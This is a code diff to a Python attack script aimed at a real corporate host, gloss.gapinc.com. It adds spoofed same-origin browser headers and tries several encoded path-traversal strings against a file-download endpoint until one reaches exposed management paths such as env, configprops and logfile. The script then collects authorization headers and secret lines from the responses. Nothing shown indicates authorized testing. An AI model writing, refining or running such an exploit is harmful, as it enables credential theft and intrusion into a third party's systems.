@@ -192,11 +192,31 @@ GLOSS_BASE = ('https://gloss.gapinc.com/api/glossOrder/fileDownload'
 GLOSS_PATHS = ['env', 'loggers', 'gateway%255croutes', 'configprops',
                'beans', 'integrations', 'logfile']
 
+GHDRS = {'Referer': 'https://gloss.gapinc.com/',
+         'Origin': 'https://gloss.gapinc.com',
+         'X-Requested-With': 'XMLHttpRequest',
+         'Accept': 'application/json, text/plain, */*',
+         'Sec-Fetch-Site': 'same-origin', 'Sec-Fetch-Mode': 'cors',
+         'Sec-Fetch-Dest': 'empty'}
+GLOSS_ENCS = ['..%5c_%256Dmanage%255c', '..%255c_%256Dmanage%255c',
+              '..%5c_%256dmanage%5c', '..%5c_%256Dmanage%2F']
+
 def act_gloss(extra):
     res = {'target': 'gloss', 'probes': {}, 'authorization_headers': [],
-           'secret_lines': [], 'success': False, 'note': ''}
+           'secret_lines': [], 'success': False, 'note': '', 'encoding': None}
+    enc = GLOSS_ENCS[0]
+    for e in GLOSS_ENCS:
+        r = http('https://gloss.gapinc.com/api/glossOrder/fileDownload?fileId='
+                 + e + 'env', headers=GHDRS)
+        res['probes']['enc:' + e] = {'code': r['code'], 'len': len(r['body'])}
+        if r['code'] == 200 and len(r['body']) > 3000:
+            enc = e
+            res['encoding'] = e
+            save_snap('gloss', 'enc_ok', r)
+            break
     for p in GLOSS_PATHS:
-        r = http(GLOSS_BASE + p)
+        r = http('https://gloss.gapinc.com/api/glossOrder/fileDownload?fileId='
+                 + enc + p, headers=GHDRS)
         meta = save_snap('gloss', 'manage_' + p.replace('%255c', '_'), r)
         res['probes'][p] = {'code': r['code'], 'len': len(r['body'])}
         for k, v in r['headers'].items():
@@ -267,6 +287,7 @@ def main():
     summary = {'ts': now, 'codes': {k: v['code'] for k, v in new['targets'].items()},
                'states': {k: v['state'] for k, v in new['targets'].items()},
                'triggers': triggers, 'force': FORCE,
+               'vantage': new.get('vantage'),
                'actions': [{'target': x['target'], 'success': x['success'],
                             'note': x['note']} for x in results]}
     print(json.dumps(summary, indent=1))
